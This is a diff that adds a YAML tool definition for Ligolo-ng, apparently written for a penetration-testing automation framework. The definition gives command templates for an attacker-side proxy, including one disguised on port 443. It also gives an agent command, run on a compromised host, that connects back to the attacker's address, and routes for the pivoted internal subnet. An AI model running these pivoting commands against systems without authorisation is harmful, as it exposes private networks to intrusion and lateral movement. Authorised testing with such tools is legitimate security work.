@@ -1,0 +1,44 @@
+name: ligolo-ng
+purpose: Ligolo-ng — fast reverse TCP/TLS tunneling and pivoting over a TUN interface (no SOCKS proxychains needed). The proxy runs on the attacker box; a lightweight agent runs on the compromised host, and the attacker reaches the pivoted network by routing packets through the ligolo TUN device.
+binary: ligolo-proxy
+install: "sudo apt install ligolo-ng   (Kali repo — provides ligolo-proxy and ligolo-agent; or download release binaries from https://github.com/nicocha30/ligolo-ng/releases)"
+platform: cross-platform
+tier: 2
+invocations:
+  - description: One-time setup, step 1 — create the ligolo TUN interface (attacker box)
+    template: "sudo ip tuntap add user {os_user} mode tun ligolo"
+    example: "sudo ip tuntap add user kali mode tun ligolo"
+  - description: One-time setup, step 2 — bring the ligolo TUN interface up (attacker box)
+    template: "sudo ip link set ligolo up"
+    example: "sudo ip link set ligolo up"
+  - description: Start the proxy (attacker C2) with a self-signed cert; listens on 11601
+    template: "ligolo-proxy -selfcert"
+    example: "ligolo-proxy -selfcert"
+  - description: Start the proxy on a custom listener address (e.g. masquerade on 443)
+    template: "ligolo-proxy -selfcert -laddr 0.0.0.0:{port}"
+    example: "ligolo-proxy -selfcert -laddr 0.0.0.0:443"
+  - description: Agent — RUN ON THE COMPROMISED TARGET, connects back to the proxy
+    template: "ligolo-agent -connect {lhost}:11601 -ignore-cert"
+    example: "ligolo-agent -connect 10.10.14.7:11601 -ignore-cert"
+  - description: Route the pivoted subnet through the TUN device (attacker, after `start`)
+    template: "sudo ip route add {target_subnet} dev ligolo"
+    example: "sudo ip route add 192.168.50.0/24 dev ligolo"
+output_parsing: |
+  Interactive proxy console. On agent callback it prints an "Agent joined" line; `session`
+  lists agents and lets you select one, `ifconfig` shows the agent's reachable networks, and
+  `start` activates the tunnel for the selected session. Once `start` succeeds and the host
+  route is added, normal tools (nmap, crackmapexec, etc.) reach the internal subnet directly —
+  no proxychains. `listener_add` sets up reverse port-forwards back through the agent.
+notes: |
+  ACTIVE, INTERACTIVE, LONG-RUNNING pivoting infrastructure. The binary set is split:
+  `ligolo-proxy` runs HERE (attacker/C2) and is what Hannibal launches; `ligolo-agent` is a
+  separate binary you deliver to and run on the compromised host (Linux/Windows/macOS builds
+  exist). Creating the TUN interface and adding host routes need root. Keep the tunnel strictly
+  within engagement scope — it exposes an entire internal network to the attacker host. Tear it
+  down (remove the route, stop the proxy, kill the agent) at the end of the engagement. Pairs
+  with: a foothold/shell (e.g. penelope, msf) to land and run the agent; then recon/lateral tools
+  run straight over the tunnel.
+attack_technique_ids:
+  - T1572       # Protocol Tunneling
+  - T1090.001   # Proxy: Internal Proxy
+  - T1095       # Non-Application Layer Protocol (raw TCP/TLS tunnel)
